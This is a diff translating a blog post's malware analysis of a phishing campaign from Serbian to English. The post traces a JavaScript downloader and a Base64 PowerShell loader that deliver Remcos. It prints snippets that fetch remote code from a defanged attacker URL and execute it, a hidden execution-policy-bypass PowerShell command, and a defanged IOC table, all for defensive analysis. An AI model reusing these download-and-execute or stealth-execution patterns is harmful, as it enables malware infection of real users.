@@ -1,76 +1,76 @@
 ---
-title: "Malver u poslovnim emailovima: analiza i primeri zlonamernih skripti"
+title: "Malware in Business Emails: Analysis and Examples of Malicious Scripts"
 date: 2025-06-05
 categories: [deobfuscation]
 tags: [deobfuscation, virustotal]
 
-description: "Masovna zlonamerna email kampanja stiže do gotovo svih inboxa, pažljivo maskirana tako da je čak i Gmail-ov anti-spam nije uspeo da detektuje. Detalji headera otkrivaju da priloženi fajl nije PDF, već slika navodne fakture, a link vodi ka .js fajlu. Analiza pokriva GeoIP i cloaking tehnike, Crowdsourced IDS detekcije (Remcos RAT C2, ReverseLoader), lančanu infekciju preko .js i PowerShell fajlova, kao i detaljnu deobfuskaciju JavaScript downloadera i Base64-enkodiranog PowerShell loadera koji na kraju isporučuje Remcos malver."
+description: "A mass malicious email campaign is reaching almost every inbox, disguised so carefully that even Gmail's anti-spam failed to detect it. Header details reveal that the attached file is not a PDF but an image of an alleged invoice, with a link leading to a .js file. The analysis covers GeoIP and cloaking techniques, Crowdsourced IDS detections (Remcos RAT C2, ReverseLoader), a chained infection through .js and PowerShell files, and a detailed deobfuscation of the JavaScript downloader and the Base64-encoded PowerShell loader that ultimately delivers the Remcos malware."
 
 ---
 
-Ova poruka se masovno širi i stiže gotovo do svakog inboxa. Pažljivo je maskirana, pa čak ni Gmail-ov anti-spam sistem nije uspeo da je uhvati. Nisam imao pristup celom headeru emaila, ali je jedan korisnik sa Reddita podelio zanimljive delove headera. Iz njih se vidi da priloženi fajl zapravo nije PDF, već slika navodne fakture, a da link vodi ka .js fajlu.
+This message is spreading on a mass scale and reaching almost every inbox. It is carefully disguised, so not even Gmail's anti-spam system managed to catch it. I did not have access to the full email header, but a Reddit user shared some interesting parts of it. They show that the attached file is not actually a PDF but an image of an alleged invoice, and that the link leads to a .js file.
 
 ![Phishing Email](/assets/2025/Email/fishpam.png)
 
-Na osnovu pretrage email adrese, naleteo sam na sajt CompanyWall gde se pokazuje da je u pitanju poslovni email jednog preduzetnika iz Bačke Palanke. Izgleda da je nalog najverovatnije kompromitovan na više načina.
+While searching for the email address, I came across the CompanyWall website, which shows that it is the business email of an entrepreneur from Bačka Palanka. It appears that the account was most likely compromised in more than one way.
 
 ![Wall](/assets/2025/Email/comp.png)
 
 
 ---
 
-## Kako malver funkcioniše: GeoIP i cloaking tehnike
+## How the malware works: GeoIP and cloaking techniques
 
-Malver u ovom slučaju koristi GeoIP servis kako bi odredio geografsku lokaciju žrtve. Ovo mu omogućava prilagođavanje ponašanja u zavisnosti od regiona, izbegavanje pravnih posledica i zaobilaženje bezbednosnih mera. Na osnovu lokacije može lažno da se predstavi kao lokalni entitet, koristi lokalni jezik i cilja specifične sisteme, čime povećava efikasnost napada i otežava detekciju.
+In this case, the malware uses a GeoIP service to determine the victim's geographic location. This allows it to adapt its behavior to the region, avoid legal consequences and bypass security measures. Based on the location, it can impersonate a local entity, use the local language and target specific systems, which makes the attack more effective and harder to detect.
 
-Uz to, napadači koriste tehniku „cloaking“, gde smeštaju spam sadržaj u `.txt` fajlove u poddirektorijume pored legitimnih `.js` fajlova. Kada pretraživački botovi zatraže URL, skripta učitava sadržaj `.txt` fajla i ubacuje ga u HTML stranice, omogućavajući prikaz različitog sadržaja botovima i stvarnim korisnicima.
+In addition, the attackers use a technique called “cloaking”, placing spam content in `.txt` files in subdirectories next to legitimate `.js` files. When search engine bots request the URL, the script loads the contents of the `.txt` file and injects it into the HTML pages, so that bots and real users are shown different content.
 
 ![VirusTotal](/assets/2025/Email/fishpam2.png)
 ![VirusTotal](/assets/2025/Email/vt.png)
 
-## Crowdsourced IDS pravila i identifikovane aktivnosti
+## Crowdsourced IDS rules and identified activity
 
-Crowdsourced IDS pravila dodatno potvrđuju zlonamernu aktivnost:
+Crowdsourced IDS rules further confirm the malicious activity:
 
-- Identifikovani su Remcos RAT TLS konekcije i C2 komunikacija  
-- Exploit kit aktivnost preko kodiranih Base64 payload-a (ReverseLoader)  
-- Pokušaji egzekucije malvera sa kodiranim MZ header-ima  
-- Sumnjivi DNS zahtevi ka DynDNS domenima (`*.ddns.net`)  
-- Korišćenje `WScript.Shell` (Windows komponenta koja omogućava izvršavanje komandi iz skripti)
+- Remcos RAT TLS connections and C2 communication were identified  
+- Exploit kit activity through Base64-encoded payloads (ReverseLoader)  
+- Attempts to execute malware with encoded MZ headers  
+- Suspicious DNS requests to DynDNS domains (`*.ddns.net`)  
+- Use of `WScript.Shell` (a Windows component that allows commands to be executed from scripts)
 
 ![VirusTotal](/assets/2025/Email/vt1.png)
 
 ---
 
-## Analiza fajlova ostavljenih na sistemu
+## Analysis of files dropped on the system
 
-U analiziranom slučaju, malver je ostavio četiri fajla, uključujući jedan PowerShell modul bez detekcija i dva izvršna `.exe` fajla. Ovi `.exe` fajlovi najverovatnije sadrže glavni payload malvera.
+In the analyzed case, the malware dropped four files, including one PowerShell module with no detections and two `.exe` executables. These `.exe` files most likely contain the main malware payload.
 
 ![VirusTotal](/assets/2025/Email/vt2.png)
 
-Takođe, u priloženoj slici možete videti kako izgleda otvaranje `.txt` fajlova koji se preuzimaju sa malicioznih URL-ova. Takvi fajlovi služe za prikrivanje malicioznog koda i mogu omogućiti tzv. „cloaking“, injekciju sadržaja u legitimne stranice ili direktno preuzimanje i pokretanje dodatnih komponenti malvera.
+The attached image also shows what it looks like to open the `.txt` files downloaded from the malicious URLs. Such files are used to hide malicious code and can enable so-called “cloaking”, content injection into legitimate pages, or the direct download and execution of additional malware components.
 
 ![Primer otvaranja zlonamernog .txt fajla](/assets/2025/Email/code1.png)
 ![Primer otvaranja zlonamernog .txt fajla](/assets/2025/Email/code2.png)
 ![Primer otvaranja zlonamernog .txt fajla](/assets/2025/Email/code.png)
 
 ---
-## Lančana infekcija preko .js i PowerShell fajlova
+## Chained infection through .js and PowerShell files
 
-Analiza Execution Parents sekcije pokazuje da je zlonamerni `.exe` fajl pokrenut preko više različitih `.js` i PowerShell fajlova, što jasno ukazuje na lančanu infekciju — tipičan metod distribucije malvera putem lažnih dokumenata i skripti maskiranih kao fakture i narudžbenice.
+Analysis of the Execution Parents section shows that the malicious `.exe` file was launched through several different `.js` and PowerShell files, which clearly points to a chained infection — a typical method of distributing malware through fake documents and scripts disguised as invoices and purchase orders.
 
-Većina fajlova ima imena kao što su `"Factura"`, `"Faktura"`, `"Purchase Order"` ili koriste nasumične nazive, predstavljajući se kao legitimni dokumenti koje bi korisnici otvorili u poslovnom okruženju. Ovi JavaScript fajlovi imaju visoke stope detekcije (npr. 32/62, 29/61), što ukazuje da su prepoznati kao maliciozni.
+Most of the files have names such as `"Factura"`, `"Faktura"`, `"Purchase Order"` or use random names, posing as legitimate documents that users would open in a business environment. These JavaScript files have high detection rates (e.g. 32/62, 29/61), which shows that they are recognized as malicious.
 
-Kada korisnik otvori takav `.js` fajl, on najverovatnije koristi `WScript.Shell` da pokrene PowerShell komandu ili direktno preuzme i izvrši zlonamerni `.exe` fajl sa udaljenog servera.
+When a user opens such a `.js` file, it most likely uses `WScript.Shell` to run a PowerShell command, or directly downloads and executes the malicious `.exe` file from a remote server.
 
-Jedan primer u lancu je i PowerShell skripta (hash: `4df9f243...`) koja je korišćena kao međukorak između `.js` fajla i `.exe` payload-a. Ovo ukazuje na višefazni napad: prvo socijalni inženjering (navođenje korisnika da otvori „fakturu“), zatim skriptna egzekucija, i na kraju preuzimanje/pokretanje glavnog malvera.
+One example in the chain is a PowerShell script (hash: `4df9f243...`) that was used as an intermediate step between the `.js` file and the `.exe` payload. This points to a multi-stage attack: first social engineering (getting the user to open the “invoice”), then script execution, and finally the download and launch of the main malware.
 
 ![VirusTotal](/assets/2025/Email/vt3.png)
 ![VirusTotal](/assets/2025/Email/vt4.png)
 
 ---
 
-## Detaljna analiza JavaScript fajla
+## Detailed analysis of the JavaScript file
 
 ```js
 // PSK NameSpace's
@@ -416,33 +416,33 @@ function getPrefixForNamespace(node, namespace) {
 }
 
 ```
-Ova skripta je maliciozna i koristi obfuskaciju kako bi prikrila zlonamernu funkcionalnost. Glavni cilj joj je da preuzme i izvrši udaljeni kod sa sumnjivog URL-a koristeći:
+This script is malicious and uses obfuscation to hide its malicious functionality. Its main goal is to download and execute remote code from a suspicious URL using:
 
 ```js
 ActiveXObject
 ```
-(specifičan JavaScript interfejs za Internet Explorer koji omogućava pristup Windows COM komponentama).
+(a JavaScript interface specific to Internet Explorer that provides access to Windows COM components).
 
-Konkretno, koristi funkciju:
+Specifically, it uses the function:
 ```js
 convenes()
 ```
-da dekodira obfuscated stringove uklanjanjem karaktera.
+to decode the obfuscated strings by removing characters.
 
 ```js
 ٿ
 ```
-Na primer, URL:
+For example, the URL:
 
 ```js
 "hٿtٿtٿp...txt"
 ```
-postaje:
+becomes:
 
 ```js
 http: / / 9001lovestoblog(.)com/arquivo_a8431cbb1fe14b89bb915eba088e3469.txt
 ```
-Zatim, koristi:
+It then uses:
 
 ```js
 ActiveXObject
@@ -453,14 +453,14 @@ var anisian = new ActiveXObject("MSXML2.ServerXMLHTTP");
 anisian.open("GET", decodedUrl, false);
 anisian.send();
 ```
-da bi poslao HTTP GET zahtev i preuzeo sadržaj udaljenog fajla.
-Kada se sadržaj fajla preuzme, on se izvršava kao JavaScript kod, što se postiže korišćenjem:
+to send an HTTP GET request and download the contents of the remote file.
+Once the contents of the file are downloaded, they are executed as JavaScript code, which is done using:
 
 ```js
 new this["Function"](responseText)();
 ```
 
-Ovo efektivno omogućava daljinsko izvršavanje proizvoljnog koda, što napadaču daje punu kontrolu nad ciljnim sistemom. Ostatak skripte imitira Microsoftove printer skripte koristeći tehničke XML funkcije kao što su:
+This effectively enables remote execution of arbitrary code, giving the attacker full control over the target system. The rest of the script imitates Microsoft printer scripts by using technical XML functions such as:
 
 ```js
 SetStandardNameSpaces()
@@ -469,11 +469,11 @@ SetStandardNameSpaces()
 ```js
 createProperty()
 ```
-što služi za maskiranje namere malvera i zbunjivanje analitičkih alata. Ključna linija u napadu je izvršavanje koda iz preuzetog sadržaja, čime se potencijalno instalira dodatni malver, keylogger ili backdoor.
+which serve to disguise the malware's intent and confuse analysis tools. The key line in the attack is the execution of code from the downloaded content, which may install additional malware, a keylogger or a backdoor.
 
-Korisni linkovi ka člancima:
+Useful links to articles:
 
-### Korisni linkovi ka člancima:
+### Useful links to articles:
 
 - [Shifting threat landscapes and JavaScript obfuscation techniques – Sucuri Blog](https://blog.sucuri.net/2023/10/shifting-malware-tactics-stealthy-use-of-non-executable-txt-log-files.html#:~:text=Here%2C%20attackers%20place%20spam%20content,for%20website%20owners%20and%20developers)  
 - [Malware victimization spreads quickly – Cybersecurity News](https://cybersecuritynews.com/malware-via-txt-log-files/#:~:text=txt%20files%20is%20incomplete.,by%20several%20common%20security%20measures.&text=Protect%20yourself%20from%20vulnerabilities%20using,850%20third%2Dparty%20applications%20quickly)  
@@ -481,18 +481,18 @@ Korisni linkovi ka člancima:
 
 ---
 
-I da dodam na kraju da skida malver **Remcos**.
+I should also add that it downloads the **Remcos** malware.
 
 ---
 
-Ovde sam pokrenuo skriptu i može da se vidi ponašanje same skripte:
+Here I ran the script, and you can see how it behaves:
 - [https://app.any.run/tasks/07ba6876-7eb4-45af-b2c7-86760089e5fc](https://app.any.run/tasks/07ba6876-7eb4-45af-b2c7-86760089e5fc)
 
-## PowerShell skripta u Base64 formatu
+## PowerShell script in Base64 format
 
-Takođe sam analizirao i kod u .txt fajlu sa kojim komunicira glavni .js fajl.
+I also analyzed the code in the .txt file that the main .js file communicates with.
 
-Kod:
+Code:
 ```js
 
 function getParameterDefs(scriptContext) {
@@ -889,15 +889,15 @@ function getPrefixForNamespace(node, namespace) {
 }
 
 ```
-Ovaj .txt fajl predstavlja primer malicioznog koda koji koristi tehniku obfuskacije kako bi sakrio i pokrenuo PowerShell komandu. Na početku, fajl generiše veoma dugačak Base64 string koji zapravo sadrži PowerShell skriptu. Međutim, da bi se otežala analiza, unutar tog stringa su namerno ubačeni specijalni karakteri `(ٿ)` koji zamagljuju pravi sadržaj. U nastavku izvršavanja, skripta uklanja sve te umetnute karaktere, dekodira prečišćeni Base64 string i tako dobija validan PowerShell kod.
+This .txt file is an example of malicious code that uses obfuscation to hide and launch a PowerShell command. At the beginning, the file generates a very long Base64 string that actually contains a PowerShell script. However, to make analysis harder, special characters `(ٿ)` were deliberately inserted into the string to obscure its real content. Later in the execution, the script removes all of the inserted characters, decodes the cleaned Base64 string and obtains valid PowerShell code.
 
-PowerShell kod koristi promenljivu $borschts u kojoj je smešten dugačak Base64 enkodiran string. Taj string sadrži obfuskiranu PowerShell skriptu zapakovanu u Unicode formatu. Da bi se skripta mogla izvršiti, prvo se vrši dekodiranje Base64 niza u bajt niz, a zatim se taj niz konvertuje u Unicode string pomoću `[System.Text.Encoding]::Unicode.GetString()`. Rezultat je originalna PowerShell skripta, sada u čitljivom obliku, ali i dalje skrivena unutar promenljive `$hemifacial`.
+The PowerShell code uses the variable $borschts, which holds a long Base64-encoded string. That string contains an obfuscated PowerShell script packed in Unicode format. To make the script executable, the Base64 string is first decoded into a byte array, which is then converted into a Unicode string using `[System.Text.Encoding]::Unicode.GetString()`. The result is the original PowerShell script, now in readable form but still hidden inside the variable `$hemifacial`.
 
 ```powershell
 $hemifacial=[System.Text.Encoding]::Unicode.GetString([System.Convert]::FromBase64String($borschts));
 ```
 
-Nakon što se originalna skripta rekonstruiše, ona se izvršava pomoću `Invoke-Expression`, što omogućava dinamičko pokretanje koda koji je prethodno bio enkodiran i sakriven. Ova tehnika omogućava malicioznom autoru da sakrije pravu prirodu skripte u nečitljivom obliku i time oteža analizu i detekciju malvera od strane antivirusnih alata.
+Once the original script is reconstructed, it is executed using `Invoke-Expression`, which allows dynamic execution of code that was previously encoded and hidden. This technique lets the malicious author hide the true nature of the script in unreadable form and makes it harder for antivirus tools to analyze and detect the malware.
 
 ```powershell
 Invoke-Expression $hemifacial
@@ -906,7 +906,16 @@ Invoke-Expression $hemifacial
 ```powershell
 powershell -windowstyle hidden -noprofile -executionpolicy bypass -c
 ```
-Osigurava se da skripta izvršava u potpunoj tišini (bez vidljivog prozora), bez uticaja korisničkih profila, i bez ograničenja koja bi sprečila izvršenje koda, čime se povećava šansa da maliciozni payload uspešno prođe neprimećeno.
+This ensures that the script runs completely silently (with no visible window), unaffected by user profiles and without restrictions that would prevent the code from executing, which increases the chance that the malicious payload goes unnoticed.
 
 ![VirusTotal](/assets/2025/Email/evil.png)
 
+## Indicators of Compromise (IOC)
+
+| Type | Indicator | Description |
+| :--- | :--- | :--- |
+| Domain | `9001lovestoblog[.]com` | Hosts the second stage of the script |
+| URL | `hxxp://9001lovestoblog[.]com/arquivo_a8431cbb1fe14b89bb915eba088e3469.txt` | File the JavaScript downloader fetches and executes |
+{: .ioc }
+
+_Domains, URLs and IP addresses are defanged so they cannot be opened by accident._
